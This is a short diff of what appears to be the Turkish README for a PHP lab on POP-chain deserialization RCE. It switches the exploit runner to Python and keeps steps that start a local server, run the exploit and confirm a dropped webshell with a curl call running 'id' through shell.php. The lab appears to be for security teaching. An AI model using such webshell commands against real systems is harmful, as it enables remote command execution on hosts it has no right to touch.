@@ -16,8 +16,8 @@ content ile dosya yazma (webshell drop).
 cd PHP/Labs/pop_chain_rce
 php -S localhost:8000
 
-# 2) ayrı terminalde exploit'i çalıştır
-php exploit.php
+# 2) ayrı terminalde exploit'i çalıştır (pip install requests)
+python3 exploit.py
 
 # 3) webshell'i doğrula
 curl "http://localhost:8000/shell.php?command=id"
